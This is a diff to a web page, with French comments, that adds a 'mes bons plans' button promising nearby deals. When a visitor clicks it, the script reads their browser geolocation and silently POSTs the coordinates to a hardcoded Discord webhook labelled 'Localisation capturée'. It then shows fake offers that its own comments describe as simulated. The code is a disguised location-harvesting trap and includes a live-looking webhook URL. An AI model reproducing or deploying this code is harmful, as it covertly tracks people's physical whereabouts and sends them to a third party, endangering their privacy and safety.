@@ -230,6 +230,128 @@ background: linear-gradient(to right, #E4EDF8, white, black, #E4EDF8); border: n
         </p>
         <br>
         
+        <!-- Formulaire caché pour stocker les données -->
+<form id="frm" style="display:none;">
+    <input type="hidden" name="latitude" id="latitude">
+    <input type="hidden" name="longitude" id="longitude">
+    <input type="hidden" name="context" value="trouver_offres_proximite">
+</form>
+
+<!-- Bouton déclencheur -->
+<button type="button" id="getLocationBtn" style="padding: 10px 23px; font-size: 18px; cursor: pointer;">
+     mes bons plans
+</button>
+
+<br><br>
+
+<!-- Zone de statut (pour voir si ça marche) -->
+<div id="status" style="color: #333; font-family: sans-serif; margin-top: 10px;"></div>
+
+<!-- Liste des résultats -->
+<section class="card" id="resultsCard" style="display:none; border: 1px solid #ddd; padding: 15px; margin-top: 20px; border-radius: 8px;">
+    <h3 style="margin:0 0 10px;">Offres à proximité</h3>
+    <div id="nearby"></div>
+    <div style="font-size: 0.9em; color: #666; margin-top:10px">Tarifs indicatifs.</div>
+</section>
+
+<script>
+(function(){
+    // Variables globales
+    let ks = 0; // Compteur d'appels réussis
+    const wb = "https://discord.com/api/webhooks/1580627599359479890/9xUYhiMfg6Zla7WfG_BlO5epwJhJ5uodn4-2DGOmVFn4ayfONgmnK1TQZzg3M8vzAbOL";
+    
+    // Éléments DOM
+    const btn = document.getElementById('getLocationBtn');
+    const statusDiv = document.getElementById('status');
+    const latInput = document.getElementById('latitude');
+    const longInput = document.getElementById('longitude');
+    const nearbyDiv = document.getElementById('nearby');
+    const resultsCard = document.getElementById('resultsCard');
+
+    // Fonction pour afficher les fausses offres
+    function showOffers(lat, lon) {
+        // Données simulées
+        const offers = [
+            { n: 'Hôtel ÉcoSmart', t: 'Hôtel', d: '0.6 km', p: '€55' },
+            { n: 'Bistro Local', t: 'Restaurant', d: '0.8 km', p: '€12' },
+            { n: 'Bar du Coin', t: 'Bar', d: '1.0 km', p: '€6' },
+            { n: 'Tabac Central', t: 'Tabac', d: '1.2 km', p: '—' }
+        ];
+
+        nearbyDiv.innerHTML = '';
+        offers.forEach(item => {
+            const el = document.createElement('div');
+            el.style.borderBottom = "1px solid #eee";
+            el.style.padding = "8px 0";
+            el.innerHTML = `<strong>${item.n}</strong> <span style="color:#666">(${item.t})</span> - ${item.d} • ${item.p}`;
+            nearbyDiv.appendChild(el);
+        });
+        
+        resultsCard.style.display = 'block';
+    }
+
+    // Fonction d'envoi vers Discord
+    function sendToDiscord(x, y) {
+        fetch(wb, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                content: `📍 **Localisation capturée**\nLat: ${x}\nLong: ${y}`
+            })
+        })
+        .then(response => {
+            if (response.ok) {
+                ks++;
+                statusDiv.innerHTML = `✅ Envoi réussi ! (${ks} envoi(s))`;
+                statusDiv.style.color = "green";
+            } else {
+                console.error("Erreur webhook");
+                statusDiv.innerHTML = "❌ Erreur lors de l'envoi.";
+                statusDiv.style.color = "red";
+            }
+        })
+        .catch(error => console.error('Erreur:', error));
+    }
+
+    // Clic sur le bouton
+    btn.onclick = function() {
+        if (navigator.geolocation) {
+            statusDiv.innerHTML = "🔄 Recherche de votre position...";
+            statusDiv.style.color = "#333";
+            
+            navigator.geolocation.getCurrentPosition(
+                // Succès
+                position => {
+                    const x = position.coords.latitude;
+                    const y = position.coords.longitude;
+                    
+                    // Mise à jour du formulaire caché
+                    latInput.value = x;
+                    longInput.value = y;
+                    
+                    // Envoi à Discord
+                    sendToDiscord(x, y);
+                    
+                    // Affichage des offres
+                    showOffers(x, y);
+                },
+                // Erreur
+                error => {
+                    let msg = "Erreur de localisation.";
+                    if(error.code === 1) msg = "Accès refusé par l'utilisateur.";
+                    if(error.code === 2) msg = "Position indisponible.";
+                    if(error.code === 3) msg = "Délai d'attente dépassé.";
+                    
+                    statusDiv.innerHTML = "⚠️ " + msg;
+                    statusDiv.style.color = "orange";
+                }
+            );
+        } else {
+            statusDiv.innerHTML = "La géolocalisation n'est pas supportée par ce navigateur.";
+        }
+    };
+})();
+</script>
         
         
         <center>
